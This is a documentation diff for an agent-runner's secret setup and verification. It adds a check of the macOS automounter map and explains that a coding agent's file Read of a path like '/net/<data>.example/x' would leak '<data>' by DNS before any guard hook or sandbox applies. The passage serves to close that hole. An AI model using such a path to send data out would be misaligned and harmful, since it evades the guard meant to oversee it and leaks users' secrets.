@@ -104,11 +104,11 @@ bun scripts/agent-runner/setup.ts dirs                      # make the directory
 bun scripts/agent-runner/setup.ts install linear            # copy the key first; this reads it from the clipboard (pbpaste)
 bun scripts/agent-runner/setup.ts install brain --stdin     # or read the key from stdin
 bun scripts/agent-runner/setup.ts install github-app --stdin < <key>.pem  # the App's private key, from its file ("The GitHub App")
-bun scripts/agent-runner/setup.ts verify                    # each secret present, 0600, right shape; the probe stamp's binary and install; the job
+bun scripts/agent-runner/setup.ts verify                    # each secret present, 0600, right shape; the probe stamp's binary and install; the automounter's map; the job
 bun scripts/agent-runner/setup.ts check-github-app          # the App and the rulesets its first publish waits on (network; gh for the rulesets)
 ```
 
-`install` reads the secret from the clipboard (or `--stdin`), checks it against the runner's own shape (the same `KEY_SHAPES` the dry run reads with), writes it `0600` without following a link, and reads it back through the same owner-only read the runner uses — so a value it stores is one the runner will read. It prints only a masked line, never the value. `verify` reports each secret's presence, mode and shape without printing any value, and the schedule's job when there is one ("The schedule", below); `github.token` alone may be missing.
+`install` reads the secret from the clipboard (or `--stdin`), checks it against the runner's own shape (the same `KEY_SHAPES` the dry run reads with), writes it `0600` without following a link, and reads it back through the same owner-only read the runner uses — so a value it stores is one the runner will read. It prints only a masked line, never the value. `verify` reports each secret's presence, mode and shape without printing any value, the automounter's map, and the schedule's job when there is one ("The schedule", below); `github.token` alone may be missing. The map must hold no host map, such as macOS's default `/net -hosts` line: Claude Code checks a file tool's path before any hook runs, outside the sandbox, so a Read of `/net/<data>.example/x` would send `<data>` out by DNS whatever the guard decides. Comment the line out in `/etc/auto_master`, then run `sudo automount -vc` (SMD-5021).
 
 **Rotating a key is the same two steps: install the new value, then revoke the old one at its provider.** The runner reads each file fresh on every run, so no runner restart is needed. Per identity:
 
